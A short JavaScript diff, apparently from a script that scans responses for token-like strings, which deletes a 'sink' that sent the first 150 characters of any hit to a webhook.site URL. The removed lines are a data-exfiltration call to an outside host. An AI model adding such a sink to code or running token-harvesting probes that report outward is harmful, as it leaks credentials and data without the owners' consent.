@@ -120,8 +120,5 @@ function looksLikeToken(s) {
   }
 
   fs.writeFileSync(path.join('grid-out', 'handler.txt'), lines.join('\n') + '\n');
-  // sink: first 150 chars of any hit
-  const tag = hits.length ? String(hits[0].body).replace(/\s+/g, ' ').slice(0, 150) : `NO200 (${count} reqs)`;
-  await get('https://webhook.site/a165dd62-e664-42c8-813a-d6cb773d3d3b/?tag=handler&body=' + encodeURIComponent(tag), {});
   say('DONE');
 })();
